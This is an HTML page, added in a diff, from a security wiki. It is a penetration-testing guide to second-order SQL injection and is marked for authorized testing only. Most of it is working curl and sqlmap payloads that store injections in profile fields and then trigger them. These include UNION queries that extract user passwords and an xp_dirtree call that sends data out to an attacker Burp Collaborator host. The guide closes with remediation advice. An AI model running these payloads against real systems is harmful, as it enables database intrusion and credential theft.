@@ -1,0 +1,285 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing Second-Order SQL Injection | risks.dev</title>
+<meta name="description" content="Detect and exploit second-order SQL injection vulnerabilities where malicious input is stored in a database and later executed in an unsafe SQL query...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-second-order-sql-injection">
+<meta property="og:title" content="Performing Second-Order SQL Injection | risks.dev">
+<meta property="og:description" content="Detect and exploit second-order SQL injection vulnerabilities where malicious input is stored in a database and later executed in an unsafe SQL query...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-second-order-sql-injection">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/web-application-security">Web application security</a></nav>
+<h1>Performing Second-Order SQL Injection</h1>
+<p class="lead">Detect and exploit second-order SQL injection vulnerabilities where malicious input is stored in a database and later executed in an unsafe SQL query during a different application operation.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When first-order SQL injection testing reveals proper input sanitization at storage time</li>
+<li>During penetration testing of applications with user-generated content stored in databases</li>
+<li>When testing multi-step workflows where stored data feeds subsequent database queries</li>
+<li>During assessment of admin panels that display or process user-submitted data</li>
+<li>When evaluating stored procedure execution paths that use previously stored data</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Burp Suite Professional for request tracking across application flows</li>
+<li>SQLMap with second-order injection support (--second-url flag)</li>
+<li>Understanding of SQL injection fundamentals and blind extraction techniques</li>
+<li>Two or more application functions (one for storing data, another for triggering execution)</li>
+<li>Database error message monitoring or blind technique knowledge</li>
+<li>Multiple user accounts for testing stored data across different contexts</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-identify-storage-and-trigger-points">Step 1 — Identify Storage and Trigger Points</h3>
+<pre tabindex="0"><code># Map the application to identify:
+# 1. STORAGE POINTS: Where user input is saved to database
+#    - User registration (username, email, address)
+#    - Profile update forms
+#    - Comment/review submission
+#    - File upload metadata
+#    - Order/booking details
+
+# 2. TRIGGER POINTS: Where stored data is used in queries
+#    - Admin panels displaying user data
+#    - Report generation
+#    - Search functionality using stored preferences
+#    - Password reset using stored email
+#    - Export/download features
+
+# Register a user with SQL injection in the username
+curl -X POST http://target.com/register \
+  -d &quot;username=admin'--&amp;password=test123&amp;email=test@test.com&quot;</code></pre>
+<h3 id="s-step-2-inject-payloads-via-storage-points">Step 2 — Inject Payloads via Storage Points</h3>
+<pre tabindex="0"><code># Store SQL injection payload in username during registration
+curl -X POST http://target.com/register \
+  -d &quot;username=test' OR '1'='1'--&amp;password=Test1234&amp;email=test@test.com&quot;
+
+# Store injection in profile fields
+curl -X POST http://target.com/api/profile \
+  -H &quot;Cookie: session=AUTH_TOKEN&quot; \
+  -d &quot;display_name=test' UNION SELECT password FROM users WHERE username='admin'--&quot;
+
+# Store injection in address field
+curl -X POST http://target.com/api/address \
+  -H &quot;Cookie: session=AUTH_TOKEN&quot; \
+  -d &quot;address=123 Main St' OR 1=1--&amp;city=Test&amp;zip=12345&quot;
+
+# Store injection in comment/review
+curl -X POST http://target.com/api/review \
+  -H &quot;Cookie: session=AUTH_TOKEN&quot; \
+  -d &quot;product_id=1&amp;review=Great product' UNION SELECT table_name FROM information_schema.tables--&quot;</code></pre>
+<h3 id="s-step-3-trigger-execution-of-stored-payloads">Step 3 — Trigger Execution of Stored Payloads</h3>
+<pre tabindex="0"><code># Trigger via password change (uses stored username)
+curl -X POST http://target.com/change-password \
+  -H &quot;Cookie: session=AUTH_TOKEN&quot; \
+  -d &quot;old_password=Test1234&amp;new_password=NewPass123&quot;
+
+# Trigger via admin user listing
+curl -H &quot;Cookie: session=ADMIN_TOKEN&quot; http://target.com/admin/users
+
+# Trigger via data export
+curl -H &quot;Cookie: session=AUTH_TOKEN&quot; http://target.com/api/export-data
+
+# Trigger via search using stored preferences
+curl -H &quot;Cookie: session=AUTH_TOKEN&quot; http://target.com/api/recommendations
+
+# Trigger via report generation
+curl -H &quot;Cookie: session=ADMIN_TOKEN&quot; &quot;http://target.com/admin/reports?type=user-activity&quot;</code></pre>
+<h3 id="s-step-4-use-sqlmap-for-second-order-injection">Step 4 — Use SQLMap for Second-Order Injection</h3>
+<pre tabindex="0"><code># SQLMap with --second-url for second-order injection
+# Store payload at registration, trigger at profile page
+sqlmap -u &quot;http://target.com/register&quot; \
+  --data=&quot;username=*&amp;password=test&amp;email=test@test.com&quot; \
+  --second-url=&quot;http://target.com/profile&quot; \
+  --cookie=&quot;session=AUTH_TOKEN&quot; \
+  --batch --dbs
+
+# Use --second-req for complex trigger requests
+sqlmap -u &quot;http://target.com/api/update-profile&quot; \
+  --data=&quot;display_name=*&quot; \
+  --second-req=trigger_request.txt \
+  --cookie=&quot;session=AUTH_TOKEN&quot; \
+  --batch --tables
+
+# Content of trigger_request.txt:
+# GET /admin/users HTTP/1.1
+# Host: target.com
+# Cookie: session=ADMIN_TOKEN</code></pre>
+<h3 id="s-step-5-blind-second-order-extraction">Step 5 — Blind Second-Order Extraction</h3>
+<pre tabindex="0"><code># Boolean-based blind: Check if stored payload causes different behavior
+# Store: test' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='admin')='a'--
+curl -X POST http://target.com/api/profile \
+  -H &quot;Cookie: session=AUTH_TOKEN&quot; \
+  -d &quot;display_name=test' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='admin')='a'--&quot;
+
+# Trigger and observe response difference
+curl -H &quot;Cookie: session=AUTH_TOKEN&quot; http://target.com/profile
+
+# Time-based blind second-order
+# Store: test'; WAITFOR DELAY '0:0:5'--
+curl -X POST http://target.com/api/profile \
+  -H &quot;Cookie: session=AUTH_TOKEN&quot; \
+  -d &quot;display_name=test'; WAITFOR DELAY '0:0:5'--&quot;
+
+# Out-of-band extraction via DNS
+# Store: test'; EXEC xp_dirtree '\\attacker.burpcollaborator.net\share'--
+curl -X POST http://target.com/api/profile \
+  -H &quot;Cookie: session=AUTH_TOKEN&quot; \
+  -d &quot;display_name=test'; EXEC master..xp_dirtree '\\\\attacker.burpcollaborator.net\\share'--&quot;</code></pre>
+<h3 id="s-step-6-escalate-to-full-database-compromise">Step 6 — Escalate to Full Database Compromise</h3>
+<pre tabindex="0"><code># Once injection is confirmed, enumerate database
+# Store UNION-based payload
+curl -X POST http://target.com/api/profile \
+  -d &quot;display_name=test' UNION SELECT GROUP_CONCAT(table_name) FROM information_schema.tables WHERE table_schema=database()--&quot;
+
+# Extract credentials
+curl -X POST http://target.com/api/profile \
+  -d &quot;display_name=test' UNION SELECT GROUP_CONCAT(username,0x3a,password) FROM users--&quot;
+
+# Trigger execution and read results
+curl http://target.com/profile</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Second-Order Injection</td>
+<td>SQL payload stored safely, then executed unsafely in a later operation</td>
+</tr>
+<tr>
+<td>Storage Point</td>
+<td>Application function where malicious input is saved to the database</td>
+</tr>
+<tr>
+<td>Trigger Point</td>
+<td>Separate function that retrieves stored data and uses it in an unsafe query</td>
+</tr>
+<tr>
+<td>Trusted Data Assumption</td>
+<td>Developer assumes database-stored data is safe, skipping parameterization</td>
+</tr>
+<tr>
+<td>Stored Procedure Chains</td>
+<td>Injection through stored procedures that use previously saved user data</td>
+</tr>
+<tr>
+<td>Deferred Execution</td>
+<td>Payload may not execute until hours or days after initial storage</td>
+</tr>
+<tr>
+<td>Cross-Context Injection</td>
+<td>Data stored by one user triggers execution in another user&#39;s context</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>SQLMap</td>
+<td>Automated SQL injection with --second-url support for second-order attacks</td>
+</tr>
+<tr>
+<td>Burp Suite</td>
+<td>Request tracking and comparison across storage and trigger endpoints</td>
+</tr>
+<tr>
+<td>OWASP ZAP</td>
+<td>Automated scanning with injection detection</td>
+</tr>
+<tr>
+<td>Commix</td>
+<td>Automated command injection tool supporting second-order techniques</td>
+</tr>
+<tr>
+<td>Custom Python scripts</td>
+<td>Building automated storage-and-trigger exploitation chains</td>
+</tr>
+<tr>
+<td>DBeaver/DataGrip</td>
+<td>Direct database access for verifying stored payloads</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<ol>
+<li><strong>Username-Based Attack</strong> — Register with a SQL injection payload as username; the payload executes when an admin views the user list</li>
+<li><strong>Password Change Exploitation</strong> — Store injection in username; when changing password, the application uses the stored username in an unsafe UPDATE query</li>
+<li><strong>Report Generation Attack</strong> — Inject payload in stored data fields; triggering report generation uses stored data in aggregate queries</li>
+<li><strong>Cross-User Injection</strong> — Inject payload in a shared data field (comments, reviews) that triggers when another user or admin processes the data</li>
+<li><strong>Export Function Exploit</strong> — Inject payload in profile data that triggers during CSV/PDF export operations</li>
+</ol>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Second-Order SQL Injection Report
+- **Target**: http://target.com
+- **Storage Point**: POST /register (username field)
+- **Trigger Point**: GET /admin/users (admin panel)
+- **Database**: MySQL 8.0
+
+### Attack Flow
+1. Registered user with username: `admin' UNION SELECT password FROM users--`
+2. Application stored username safely using parameterized INSERT
+3. Admin panel retrieves usernames with unsafe string concatenation in SELECT
+4. Injected SQL executes, revealing all user passwords in admin view
+
+### Data Extracted
+| Table | Columns | Records |
+|-------|---------|---------|
+| users | username, password, email | 150 |
+| admin_tokens | token, user_id | 3 |
+
+### Remediation
+- Use parameterized queries for ALL database operations, including reads
+- Never trust data retrieved from the database as safe
+- Implement output encoding when displaying database content
+- Apply least-privilege database permissions
+- Enable SQL query logging for detecting injection attempts</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/web-application-security">Web application security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-second-order-sql-injection</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1505.003, T1083, T1055</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-sqlmap">SQLMap</a>, <a href="/wiki/security-tools#t-burp-suite">Burp Suite</a>, <a href="/wiki/security-tools#t-owasp-zap">OWASP ZAP</a>, <a href="/wiki/security-tools#t-commix">Commix</a>, <a href="/wiki/security-tools#t-custom-python-scripts">Custom Python scripts</a>, <a href="/wiki/security-tools#t-dbeaver-datagrip">DBeaver/DataGrip</a></li>
+<li><a href="/skills/performing-second-order-sql-injection/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/exploiting-sql-injection-with-sqlmap">Exploiting SQL Injection with sqlmap</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-sql-injection-vulnerabilities">Exploiting SQL Injection Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-nosql-injection-vulnerabilities">Exploiting NoSQL Injection Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-web-application-firewall-bypass">Performing Web Application Firewall Bypass</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-http-request-smuggling">Exploiting HTTP Request Smuggling</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
